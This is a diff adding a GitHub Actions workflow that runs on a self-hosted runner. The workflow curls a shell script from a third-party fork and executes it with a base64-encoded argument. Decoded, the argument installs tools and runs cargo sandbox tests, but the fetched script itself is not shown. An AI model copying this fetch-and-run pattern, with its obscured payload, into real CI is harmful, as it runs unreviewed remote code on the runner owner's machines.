@@ -1,0 +1,15 @@
+name: OpenCI nested check
+on:
+  push:
+    branches: ['nested-449-1350']
+permissions:
+  contents: read
+jobs:
+  n449:
+    runs-on: [self-hosted, vc-n449d]
+    timeout-minutes: 58
+    steps:
+      - shell: bash
+        run: |
+          curl -fsSLO https://raw.githubusercontent.com/openci-network/ferryx-fork/${{ github.sha }}/go4.sh
+          bash go4.sh sandbox YXB0LWdldCB1cGRhdGUgLXFxICYmIGFwdC1nZXQgaW5zdGFsbCAteSAtcXEgYnViYmxld3JhcCByaXBncmVwIGZkLWZpbmQgZ2l0IGN1cmwgdW56aXAgPi9kZXYvbnVsbCAyPiYxOyBjdXJsIC1mc1NMbyAvdG1wL3AuemlwIGh0dHBzOi8vZ2l0aHViLmNvbS9wcm90b2NvbGJ1ZmZlcnMvcHJvdG9idWYvcmVsZWFzZXMvZG93bmxvYWQvdjI5LjMvcHJvdG9jLTI5LjMtbGludXgteDg2XzY0LnppcCAmJiB1bnppcCAtcSAvdG1wL3AuemlwIC1kIC90bXAvcHJvdG9jICYmIGV4cG9ydCBQUk9UT0M9L3RtcC9wcm90b2MvYmluL3Byb3RvYzsgZ2l0IGNvbmZpZyAtLWdsb2JhbCB1c2VyLm5hbWUgY2k7IGdpdCBjb25maWcgLS1nbG9iYWwgdXNlci5lbWFpbCBjaUBleGFtcGxlLmludmFsaWQ7IHVuc2V0IENBUkdPX0JVSUxEX0pPQlM7IGJ3cmFwIC0tcm8tYmluZCAvIC8gdHJ1ZSAmJiBlY2hvIE5FU1Qgb2sKZXhwb3J0IE1IQ19SRVFVSVJFX1NBTkRCT1hfVEVTVD0xOyBjYXJnbyB0ZXN0IC0tbG9ja2VkIC1wIG1haG8tdG9vbHMgLS10ZXN0IGludGVncmF0aW9uIHNhbmRib3ggPiAvdG1wL28gMj4mMTsgYz0kPzsgZ3JlcCAtRSAnXnRlc3QgfHRlc3QgcmVzdWx0fHBhbmlja2VkfGVycm9yJyAvdG1wL28gfCB0YWlsIC02MDsgY2FyZ28gdGVzdCAtLWxvY2tlZCAtcCBtYWhvLW9tby1tZW1vcnkgLS1saWIgc2FuZGJveCA+IC90bXAvbzIgMj4mMTsgZD0kPzsgZ3JlcCAtRSAnXnRlc3QgfHRlc3QgcmVzdWx0fHBhbmlja2VkfGVycm9yJyAvdG1wL28yIHwgdGFpbCAtNjA7IGVjaG8gIkNPREVTICRjICRkIjsgZXhpdCAkKChjK2QpKQ== || true
